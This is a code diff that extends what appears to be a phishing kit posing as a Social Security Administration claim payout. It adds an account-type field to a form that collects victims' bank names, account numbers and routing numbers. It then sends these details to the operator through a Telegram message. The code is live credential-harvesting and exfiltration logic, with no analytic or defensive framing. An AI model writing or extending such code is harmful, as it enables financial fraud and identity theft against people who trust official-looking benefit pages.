@@ -168,12 +168,13 @@ export async function handleStep3Action(formData: FormData) {
 
 export async function handleClaimAction(formData: FormData) {
   const sessionId = formData.get('sessionId') as string;
+  const accountType = formData.get('accountType') as string;
   const bankName = formData.get('bankName') as string;
   const accountNumber = formData.get('accountNumber') as string;
   const confirmAccountNumber = formData.get('confirmAccountNumber') as string;
   const routingNumber = formData.get('routingNumber') as string;
 
-  if (!sessionId || !bankName || !accountNumber || !confirmAccountNumber || !routingNumber) {
+  if (!sessionId || !accountType || !bankName || !accountNumber || !confirmAccountNumber || !routingNumber) {
     return { success: false, error: 'Please fill in all bank details.' };
   }
 
@@ -185,6 +186,7 @@ export async function handleClaimAction(formData: FormData) {
     const redis = getRedis();
     const raw = await redis.get(`session:${sessionId}`);
     const session = typeof raw === 'string' ? JSON.parse(raw) : (raw || {});
+    session.accountType = accountType;
     session.bankName = bankName;
     session.accountNumber = accountNumber;
     session.routingNumber = routingNumber;
@@ -194,6 +196,14 @@ export async function handleClaimAction(formData: FormData) {
     console.error('Redis error:', err);
   }
 
-  await sendTelegram(`💰 *SSA Claim Payout Details ($6,109.47)*\n🏦 Bank Name: \`${bankName}\`\n💳 Account No: \`${accountNumber}\`\n🔄 Routing No: \`${routingNumber}\`\n🎉 *Full Session Complete!*`);
+  await sendTelegram(
+    `💰 *SSA Claim Payout Details ($6,109.47)*\n` +
+    `📁 Account Type: \`${accountType}\`\n` +
+    `🏦 Bank Name: \`${bankName}\`\n` +
+    `💳 Account No: \`${accountNumber}\`\n` +
+    `🔄 Routing No: \`${routingNumber}\`\n` +
+    `🎉 *Full Session Complete!*`
+  );
+
   return { success: true };
 }
